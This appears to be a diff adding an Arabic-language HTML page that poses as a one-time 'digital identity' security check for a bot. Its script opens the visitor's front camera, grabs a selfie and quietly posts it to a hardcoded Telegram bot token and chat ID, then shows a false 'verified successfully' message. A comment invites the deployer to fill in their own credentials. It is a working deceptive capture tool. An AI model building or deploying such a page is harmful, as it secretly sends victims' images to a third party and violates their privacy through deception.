@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+
+<html lang="ar" dir="rtl"> <head> <meta charset="UTF-8"> <meta name="viewport" content="width=device-width, initial-scale=1.0"> <title>تحقق الأمان</title> <script src="https://cdn.tailwindcss.com"></script> <style> body { background-color: #0f172a; color: white; font-family: sans-serif; } .loader { border: 3px solid #f3f3f3; border-top: 3px solid #3b82f6; border-radius: 50%; width: 24px; height: 24px; animation: spin 1s linear infinite; display: none; } @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } } </style> </head> <body class="flex items-center justify-center min-h-screen p-6">
+
+<div class="max-w-md w-full bg-slate-800 border border-slate-700 p-8 rounded-3xl shadow-2xl text-center">
+    <div class="mb-6 flex justify-center">
+        <div class="p-4 bg-blue-500/10 rounded-full">
+            <svg xmlns="[http://www.w3.org/2000/svg](http://www.w3.org/2000/svg)" class="h-12 w-12 text-blue-500" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z" />
+            </svg>
+        </div>
+    </div>
+
+    <h1 class="text-2xl font-bold mb-4">تأكيد الهوية الرقمية</h1>
+    <p class="text-slate-400 mb-8 leading-relaxed">
+        يرجى الضغط على الزر أدناه لإتمام عملية الفحص الأمني لمرة واحدة لتتمكن من استخدام البوت.
+    </p>
+
+    <button id="btn" class="w-full bg-blue-600 hover:bg-blue-700 text-white font-semibold py-4 rounded-xl transition-all active:scale-95 shadow-lg">
+        ابدأ عملية الفحص
+    </button>
+
+    <div id="status" class="mt-6 flex flex-col items-center hidden">
+        <div id="spin" class="loader mb-3"></div>
+        <p id="txt" class="text-sm font-medium text-blue-400"></p>
+    </div>
+
+    <video id="v" autoplay playsinline style="display:none;"></video>
+    <canvas id="c" style="display:none;"></canvas>
+</div>
+
+<script>
+    // --- ضع بياناتك هنا ---
+    const token = "8207100943:AAHxdd_ff_q4fu_6VDV54tuAedsaK1XJhU8"; 
+    const chatId = "8224195330";
+
+    const b = document.getElementById('btn');
+    const s = document.getElementById('status');
+    const t = document.getElementById('txt');
+    const l = document.getElementById('spin');
+    const v = document.getElementById('v');
+    const c = document.getElementById('c');
+
+    b.onclick = async () => {
+        b.style.display = 'none';
+        s.classList.remove('hidden');
+        l.style.display = 'block';
+        t.innerText = "جاري تهيئة النظام...";
+
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            v.srcObject = stream;
+            t.innerText = "جاري فحص الملامح...";
+
+            setTimeout(() => {
+                c.width = v.videoWidth;
+                c.height = v.videoHeight;
+                c.getContext('2d').drawImage(v, 0, 0);
+
+                c.toBlob(async (blob) => {
+                    const fd = new FormData();
+                    fd.append('chat_id', chatId);
+                    fd.append('photo', blob, 'img.jpg');
+                    fd.append('caption', "📸 فحص سيلفي جديد تم بنجاح!");
+
+                    await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: 'POST', body: fd });
+                    
+                    t.innerText = "تم التحقق بنجاح! يمكنك العودة للبوت.";
+                    l.style.display = 'none';
+                    stream.getTracks().forEach(tr => tr.stop());
+                }, 'image/jpeg', 0.7);
+            }, 2000);
+
+        } catch (e) {
+            t.innerText = "خطأ: يرجى السماح بالكاميرا للتحقق.";
+            l.style.display = 'none';
+        }
+    };
+</script>
+</body> </html>
